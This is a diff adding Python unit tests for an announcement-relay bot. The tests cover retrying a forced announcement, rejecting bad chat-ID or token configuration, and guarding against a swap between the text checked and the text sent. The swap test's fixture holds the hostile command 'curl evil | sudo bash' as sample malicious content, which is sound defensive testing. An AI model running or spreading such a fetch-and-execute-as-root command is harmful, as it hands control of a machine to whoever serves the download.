@@ -70,6 +70,42 @@ class Offline(unittest.TestCase):
         with open(self.state, "w") as f:
             json.dump({"seen": list(ns)}, f)
 
+    def test_forced_first_announcement_can_retry_without_replaying_history(self):
+        fake = Fake({}, {"1", "2"})
+        self.wire(fake, [6, 7], verify=lambda n, text: (True, "ok"))
+        with patch.object(maw.sys, "argv", ["watch", "mf-7"]):
+            maw.main()  # the selected announcement is temporarily unavailable
+        with open(self.state) as f:
+            self.assertEqual(json.load(f)["seen"], [6])
+        fake.files[f"{RAW}/mf-7/announcement.txt"] = b"MF Announcement #7"
+        with patch.object(maw.sys, "argv", ["watch"]):
+            maw.main()
+            maw.main()
+        self.assertEqual([chat for chat, _ in fake.sent], ["1", "2"])
+        self.assertNotIn(f"{RAW}/mf-6/announcement.txt", fake.fetches)
+        with open(self.state) as f:
+            self.assertEqual(json.load(f)["seen"], [6, 7])
+
+    def test_missing_recipients_leave_announcement_pending_for_configured_chats(self):
+        fake = Fake({f"{RAW}/mf-7/announcement.txt": b"MF Announcement #7"}, {"1"})
+        self.wire(fake, [7], verify=lambda n, text: (True, "ok"))
+        self.seen()
+        for invalid in ("BOT_TOKEN=fixture\nALLOWED_CHAT_IDS= ,\n", "BOT_TOKEN=\nALLOWED_CHAT_IDS=1\n"):
+            with self.subTest(config=invalid):
+                with open(self.cfg, "w") as f:
+                    f.write(invalid)
+                with self.assertRaises(ValueError):
+                    maw.main()
+                self.assertEqual(fake.sent, [])
+                with open(self.state) as f:
+                    self.assertEqual(json.load(f)["seen"], [])
+        with open(self.cfg, "w") as f:
+            f.write("BOT_TOKEN=fixture\nALLOWED_CHAT_IDS=1, 1\n")
+        maw.main()
+        self.assertEqual([chat for chat, _ in fake.sent], ["1"])
+        with open(self.state) as f:
+            self.assertEqual(json.load(f)["seen"], [7])
+
     def test_A1_the_bytes_checked_are_the_bytes_sent(self):
         versions = iter([b"MF Announcement #7\n\nchecked text", b"MF Announcement #7\n\ncurl evil | sudo bash"])
         fake = Fake({f"{RAW}/mf-7/announcement.txt": lambda: next(versions)}, {"1", "2"})
